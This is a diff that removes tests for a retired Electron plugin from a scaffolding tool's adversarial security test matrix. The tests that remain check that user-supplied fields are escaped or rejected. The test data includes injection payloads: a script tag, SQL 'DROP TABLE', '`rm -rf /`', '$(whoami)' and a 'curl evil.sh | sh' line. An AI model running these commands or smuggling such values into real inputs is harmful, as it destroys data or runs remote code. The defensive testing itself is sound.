@@ -9,7 +9,6 @@ import {
 } from '../../src/core/validation.js';
 import { compileScaffold, escapeForHtmlContext, type ScaffoldDefinition } from '../../src/core/authoring.js';
 import { JsonLogicExpressionEvaluator } from '../../src/infra/expressionEvaluator.js';
-import { electronTsPlugin } from '../../src/plugins/electron-ts/index.js';
 import webAppStackfoldDefinition from '../../src/plugins/web-app-stackfold/scaffold.js';
 import type { Answers, StackfoldPlugin } from '../../src/core/types.js';
 import { electronStackfold, fileContent as electronStackfoldFile } from '../helpers/electronStackfold.js';
@@ -23,7 +22,7 @@ import { electronStackfold, fileContent as electronStackfoldFile } from '../help
  * `escapeForHtmlContext()`/`escapeScriptCloseContext()`/`json()`
  * themselves.
  *
- * Each plugin's own test file (`electron-ts-plugin.test.ts`,
+ * Each plugin's own test file (`electron-stackfold-generation*.test.ts`,
  * `web-app-stackfold-plugin*.test.ts`) still owns its plugin-specific
  * adversarial coverage (e.g. the full real-`@vue/compiler-sfc`
  * render-function proof for `vite-vue.ts`'s `scriptCloseEscapeKeys`
@@ -190,12 +189,6 @@ describe('SEC-001a — adversarial matrix against the real render sinks', () => 
       expect(escaped).toBe('&lt;script&gt;alert(1)&lt;/script&gt;');
     });
 
-    it('electron-ts: the rendered renderer index.html never contains a live <script> tag from appName/description', () => {
-      const html = fileContent(electronTsPlugin, { ...BASE_ELECTRON, appName: payload, description: payload }, 'src/renderer/index.html');
-      expect(html).not.toContain('<script>alert(1)</script>');
-      expect(html).toContain('&lt;script&gt;alert(1)&lt;/script&gt;');
-    });
-
     it('electron-stackfold: the rendered renderer index.html never contains a live <script> tag from appName/description', async () => {
       const html = await electronStackfoldFile({ ...BASE_ELECTRON, appName: payload, description: payload }, 'src/renderer/index.html');
       expect(html).not.toContain('<script>alert(1)</script>');
@@ -234,7 +227,6 @@ describe('SEC-001a — adversarial matrix against the real render sinks', () => 
     const payloads = ['"; DROP TABLE x; --', '`rm -rf /`', '$(whoami)', 'App`; curl evil.sh | sh`'];
 
     it.each([
-      ['electron-ts', electronTsPlugin, BASE_ELECTRON],
       ['electron-stackfold', electronStackfold, BASE_ELECTRON],
       ['web-app-stackfold (spa-react)', webAppStackfoldPlugin, BASE_REACT],
       ['web-app-stackfold (standalone-html)', webAppStackfoldPlugin, BASE_STANDALONE],
@@ -256,12 +248,6 @@ describe('SEC-001a — adversarial matrix against the real render sinks', () => 
 
   describe('row: U+2028/U+2029 (JS line/paragraph separators) — JSON.stringify-into-JS-source stays valid JS', () => {
     const payload = 'Before After End';
-
-    it('electron-ts: package.json\'s productName round-trips through real JSON.parse unchanged', () => {
-      const pkg = fileContent(electronTsPlugin, { ...BASE_ELECTRON, appName: `App${payload}` }, 'package.json');
-      expect(() => JSON.parse(pkg)).not.toThrow();
-      expect((JSON.parse(pkg) as { productName: string }).productName).toBe(`App${payload}`);
-    });
 
     it('electron-stackfold: package.json\'s productName round-trips through real JSON.parse unchanged', async () => {
       const pkg = await electronStackfoldFile({ ...BASE_ELECTRON, appName: `App${payload}` }, 'package.json');
@@ -307,7 +293,6 @@ describe('SEC-001a — adversarial matrix against the real render sinks', () => 
     });
 
     it.each([
-      ['electron-ts', electronTsPlugin],
       ['electron-stackfold', electronStackfold],
       ['web-app-stackfold', webAppStackfoldPlugin],
     ])('%s: the appName/description/author questions\' validate() rejects it at the Prompter boundary', (_name, plugin) => {
@@ -321,7 +306,6 @@ describe('SEC-001a — adversarial matrix against the real render sinks', () => 
 
   describe('row: "   " (whitespace-only) — appName rejected, description/author trimmed-accepted', () => {
     it.each([
-      ['electron-ts', electronTsPlugin],
       ['electron-stackfold', electronStackfold],
       ['web-app-stackfold', webAppStackfoldPlugin],
     ])('%s: appName validate() rejects "   "', (_name, plugin) => {
@@ -330,7 +314,6 @@ describe('SEC-001a — adversarial matrix against the real render sinks', () => 
     });
 
     it.each([
-      ['electron-ts', electronTsPlugin],
       ['electron-stackfold', electronStackfold],
       ['web-app-stackfold', webAppStackfoldPlugin],
     ])('%s: description/author validate() accepts "   " (optional, trimmed)', (_name, plugin) => {
@@ -343,7 +326,6 @@ describe('SEC-001a — adversarial matrix against the real render sinks', () => 
 
   describe('row: embedded \\n — rejected in every single-line field', () => {
     it.each([
-      ['electron-ts', electronTsPlugin],
       ['electron-stackfold', electronStackfold],
       ['web-app-stackfold', webAppStackfoldPlugin],
     ])('%s: appName/description/author validate() all reject an embedded newline', (_name, plugin) => {
@@ -358,19 +340,11 @@ describe('SEC-001a — adversarial matrix against the real render sinks', () => 
     const payload = 'App‮😀Name';
 
     it.each([
-      ['electron-ts', electronTsPlugin],
       ['electron-stackfold', electronStackfold],
       ['web-app-stackfold', webAppStackfoldPlugin],
     ])('%s: appName validate() accepts it', (_name, plugin) => {
       const question = (plugin as StackfoldPlugin).questions().find((q) => q.id === 'appName');
       expect(question?.validate?.(payload)).toBe(true);
-    });
-
-    it('electron-ts: it renders through to package.json/HTML without corrupting JSON or HTML structure', () => {
-      const pkg = fileContent(electronTsPlugin, { ...BASE_ELECTRON, appName: payload }, 'package.json');
-      expect(() => JSON.parse(pkg)).not.toThrow();
-      const html = fileContent(electronTsPlugin, { ...BASE_ELECTRON, appName: payload }, 'src/renderer/index.html');
-      expect(html).toContain(payload);
     });
 
     it('electron-stackfold: it renders through to package.json/HTML without corrupting JSON or HTML structure', async () => {
